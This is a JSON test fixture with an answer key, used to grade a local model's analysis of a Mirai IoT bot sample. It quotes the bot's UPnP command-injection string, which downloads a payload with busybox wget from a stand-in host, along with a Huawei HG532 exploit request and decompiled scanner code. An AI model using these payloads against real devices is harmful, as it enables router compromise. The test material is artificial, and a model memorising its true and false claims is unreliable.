@@ -1,0 +1,263 @@
+{
+  "name": "Local model's 14-step investigation of capture 010cfc29",
+  "about": "Claims taken from a real report by a local Qwen model on LanPulse 1.39.86 (addresses replaced by documentation ones). In that run several true claims were lowered by rules that did not apply: the SOAP command injection was checked as process injection, 'a lock listener, not an outbound C2' was checked as C2 and as a remote shell, and the DNS resolver's port 53 was not read from a sockaddr store. The XOR-decoded credentials and the recognised HG532 exploit were not evidence the model could cite.",
+  "elf_strings": [
+    "<s:Envelope xmlns:s=\"http://schemas.xmlsoap.org/soap/envelope/\"><NewStatusURL>$(/bin/busybox wget -g 198.51.100.40 -l /tmp/.oxy -r /x.mpsl)</NewStatusURL></s:Envelope>",
+    "POST /ctrlt/DeviceUpgrade_1 HTTP/1.1\r\nAuthorization: Digest username=\"dslf-config\", realm=\"HuaweiHomeGateway\", response=\"3612f843a42db38f48f59d2a3597e19c\", algorithm=\"MD5\"",
+    "DZTVSZ^Y",
+    "VSZ^Y",
+    "EXXC",
+    "BUYC",
+    "A^MOA",
+    "mCR\u0002\u0005\u0006",
+    "SRQVB[C",
+    "GVDD@XES",
+    "DBGGXEC",
+    "&y{fj&",
+    "&lql",
+    "&dhyz",
+    "&y{fj&gl}&}jy",
+    "j;'lqhdyel'gl}"
+  ],
+  "elf_machine": 8,
+  "sample": {
+    "names": [
+      "MMaaRRiiOisecTanee.mpsl"
+    ],
+    "malwarebazaar": {
+      "status": "found",
+      "signature": "Mirai",
+      "tags": [
+        "Mirai"
+      ]
+    },
+    "yara": {
+      "matches": []
+    }
+  },
+  "ghidra": {
+    "functions": [
+      {
+        "name": "FUN_0040b3c0",
+        "address": "0040b3c0",
+        "size": 900,
+        "score": 16,
+        "why": [
+          "calls recv, send, fork, socket"
+        ]
+      },
+      {
+        "name": "FUN_00410ee0",
+        "address": "00410ee0",
+        "size": 1200,
+        "score": 15,
+        "why": [
+          "calls recv, send, connect, fork, socket"
+        ]
+      },
+      {
+        "name": "FUN_0040ad90",
+        "address": "0040ad90",
+        "size": 700,
+        "score": 12,
+        "why": [
+          "calls socket, send, bind, connect"
+        ]
+      },
+      {
+        "name": "FUN_0040f118",
+        "address": "0040f118",
+        "size": 400,
+        "score": 12,
+        "why": [
+          "calls listen, bind, socket, connect"
+        ]
+      },
+      {
+        "name": "FUN_00410540",
+        "address": "00410540",
+        "size": 500,
+        "score": 9,
+        "why": [
+          "calls send, socket, connect"
+        ]
+      }
+    ],
+    "strings": [
+      {
+        "address": "0041a8ec",
+        "value": "<s:Envelope xmlns:s=\"http://schemas.xmlsoap.org/soap/envelope/\"><NewStatusURL>$(/bin/busybox wget -g 198.51.100.40 -l /tmp/.oxy -r /x.mpsl)</NewStatusURL></s:Envelope>",
+        "used_by": [
+          "FUN_0040b3c0"
+        ]
+      },
+      {
+        "address": "0041aadc",
+        "value": "POST /ctrlt/DeviceUpgrade_1 HTTP/1.1\r\nAuthorization: Digest username=\"dslf-config\", realm=\"HuaweiHomeGateway\", response=\"3612f843a42db38f48f59d2a3597e19c\", algorithm=\"MD5\"",
+        "used_by": [
+          "FUN_0040b3c0"
+        ]
+      },
+      {
+        "address": "0041ac68",
+        "value": "DZTVSZ^Y",
+        "used_by": [
+          "FUN_00410ee0"
+        ]
+      }
+    ],
+    "decompiled": [
+      {
+        "name": "FUN_0040ad90",
+        "address": "0040ad90",
+        "c": "void FUN_0040ad90(void) {\n  fd = socket(2,1,0);\n  bind(fd,&local_src,0x10);\n  while (true) {\n    local_dst.sin_addr = rand_next();\n    local_dst.sin_port = 0x1700;\n    connect(fd,&local_dst,0x10);\n    send(fd,buf,len,0);\n  }\n}"
+      },
+      {
+        "name": "FUN_0040f118",
+        "address": "0040f118",
+        "c": "void FUN_0040f118(void) {\n  fd = socket(2,1,0);\n  local_20.sin_family = 2;\n  if (first) local_20.sin_addr = 0x100007f;\n  local_20.sin_port = 0x61f9;\n  if (bind(fd,&local_20,0x10) == -1) { connect(fd,&local_20,0x10); kill_other(); }\n  listen(fd,1);\n}"
+      },
+      {
+        "name": "FUN_00410540",
+        "address": "00410540",
+        "c": "int FUN_00410540(char *name) {\n  fd = socket(2,2,0);\n  *(undefined2 *)((int)&local_30 + 2) = 0x3500;\n  local_30.sin_addr = resolver_ip();\n  build_dns_query(buf,name);\n  connect(fd,&local_30,0x10);\n  send(fd,buf,len,0);\n  return recv(fd,ans,0x200,0);\n}"
+      }
+    ],
+    "program": {
+      "language": "MIPS:LE:32:default",
+      "big_endian": false,
+      "format": "Executable and Linking Format (ELF)"
+    }
+  },
+  "claims": [
+    {
+      "truth": true,
+      "text": "198.51.100.40 is the malware distribution server: the UPnP exploit string fetches the payload from it into /tmp/.oxy.",
+      "kind": "indicator",
+      "confidence": "confirmed",
+      "evidence": [
+        "0x0041a8ec"
+      ]
+    },
+    {
+      "truth": true,
+      "text": "The sample is identified as a Mirai-family IoT bot by the MalwareBazaar signature and tag.",
+      "kind": "family",
+      "confidence": "likely",
+      "family": "Mirai",
+      "evidence": [
+        "malwarebazaar"
+      ],
+      "expect": "likely"
+    },
+    {
+      "truth": true,
+      "text": "FUN_00410ee0 uses an XOR-encoded (single-byte key 0x37) list of default device/telnet credentials (smcadmin, admin, root, ubnt, vizxv, Zte521), the classic Mirai brute-force password list.",
+      "kind": "propagation",
+      "confidence": "likely",
+      "evidence": [
+        "0x0041ac68",
+        "0x00410ee0",
+        "table:x37-0",
+        "table:x37-4"
+      ]
+    },
+    {
+      "truth": true,
+      "text": "FUN_0040ad90 is a propagation scanner: it binds source addresses and connects to randomly-generated IP targets, sending a payload over each socket.",
+      "kind": "propagation",
+      "confidence": "likely",
+      "evidence": [
+        "0x0040ad90"
+      ]
+    },
+    {
+      "truth": true,
+      "text": "The program carries a UPnP SOAP 'DeviceUpgrade' request (POST /ctrlt/DeviceUpgrade_1, realm HuaweiHomeGateway) that injects '$(/bin/busybox wget -g 198.51.100.40 -l /tmp/.oxy ...)', a Huawei HG532 / CVE-2017-17215-style exploit used to spread.",
+      "kind": "propagation",
+      "confidence": "likely",
+      "evidence": [
+        "0x0041a8ec",
+        "0x0041aadc"
+      ]
+    },
+    {
+      "truth": true,
+      "text": "FUN_00410540 is a built-in DNS resolver that builds a DNS query and sends it to port 53, so the bot can resolve C2 hostnames itself.",
+      "kind": "network",
+      "confidence": "likely",
+      "evidence": [
+        "0x00410540"
+      ]
+    },
+    {
+      "truth": true,
+      "text": "FUN_0040f118 creates a TCP listener (socket/bind/listen) on 127.0.0.1 with port constant 0x61f9 written to the sin_port field, a local backdoor/lock listener, not an outbound C2.",
+      "kind": "network",
+      "confidence": "likely",
+      "evidence": [
+        "0x0040f118"
+      ]
+    },
+    {
+      "truth": true,
+      "text": "Its C2 name c2.example.net is stored in an XOR-encoded string table.",
+      "kind": "indicator",
+      "confidence": "likely",
+      "evidence": [
+        "table:x09-11"
+      ]
+    },
+    {
+      "truth": false,
+      "why": "no GPON request in the file",
+      "text": "It also exploits GPON routers (CVE-2018-10561).",
+      "kind": "propagation",
+      "confidence": "likely",
+      "evidence": [
+        "0x0041aadc"
+      ]
+    },
+    {
+      "truth": false,
+      "why": "The report's own reading of 0x61f9: on this little-endian CPU the stored bytes are f9 61, port 63841, and the socket is a local listener.",
+      "text": "It talks to its C2 on port 25081.",
+      "kind": "c2",
+      "confidence": "likely",
+      "evidence": [
+        "0x0040f118"
+      ]
+    },
+    {
+      "truth": false,
+      "why": "nothing writes a startup location",
+      "text": "It persists through /etc/init.d scripts.",
+      "kind": "persistence",
+      "confidence": "likely",
+      "evidence": [
+        "0x0040b3c0"
+      ]
+    },
+    {
+      "truth": false,
+      "why": "it scans telnet; nothing uses SSH",
+      "text": "It brute-forces SSH logins with its password list.",
+      "kind": "propagation",
+      "confidence": "likely",
+      "evidence": [
+        "0x00410ee0",
+        "0x0041ac68"
+      ]
+    },
+    {
+      "truth": true,
+      "text": "FUN_0040f118 binds a lock socket on 127.0.0.1 port 63841 (0x61f9 stored in sin_port by a little-endian CPU), so only one copy runs.",
+      "kind": "capability",
+      "confidence": "likely",
+      "evidence": [
+        "0x0040f118"
+      ],
+      "why": "0x61f9 in memory on little-endian MIPS is bytes f9 61, network order port 0xf961 = 63841."
+    }
+  ]
+}
